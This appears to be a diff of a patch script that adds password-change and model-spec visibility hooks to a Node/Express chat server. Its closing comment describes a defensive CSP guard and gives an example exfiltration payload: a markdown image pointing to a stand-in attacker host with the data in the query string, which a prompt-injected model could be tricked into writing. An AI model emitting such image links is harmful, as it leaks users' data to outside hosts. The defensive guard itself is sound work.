@@ -13,7 +13,12 @@ patch(
 patch(
   "/app/api/server/index.js",
   "  app.use('/api/auth', preAuthTenantMiddleware, routes.auth);",
-  "  app.use('/api/internal/warehouse-user', require('/app/kai-platform/routes.cjs').internalWarehouseRouter);\n  app.use('/activate-account', require('/app/kai-platform/routes.cjs').activationRouter);\n  app.use('/api/kai-jobs', require('/app/kai-platform/routes.cjs').jobsRouter);\n  app.use('/api/kai-files', require('/app/kai-platform/routes.cjs').filesRouter);\n  app.use('/api/auth', preAuthTenantMiddleware, routes.auth);",
+  "  app.use('/api/internal/warehouse-user', require('/app/kai-platform/routes.cjs').internalWarehouseRouter);\n  app.use('/activate-account', require('/app/kai-platform/routes.cjs').activationRouter);\n  app.use('/change-password', require('/app/kai-platform/routes.cjs').passwordRouter);\n  app.use('/api/kai-jobs', require('/app/kai-platform/routes.cjs').jobsRouter);\n  app.use('/api/kai-files', require('/app/kai-platform/routes.cjs').filesRouter);\n  app.use('/api/auth', preAuthTenantMiddleware, routes.auth);",
+);
+patch(
+  "/app/api/server/routes/config.js",
+  "      modelSpecs: sanitizeModelSpecs(excludeHiddenModelSpecs(appConfig?.modelSpecs)),",
+  "      modelSpecs: await require('/app/kai-platform/routes.cjs').visibleSpecs(req, sanitizeModelSpecs(excludeHiddenModelSpecs(appConfig?.modelSpecs))),",
 );
 // Prompt-injection exfiltration guard: a model tricked into writing ![](https://attacker/?d=<data>) would make the
 // browser send data out on render. Browsers enforce every CSP header, so this extra img-src policy holds alongside
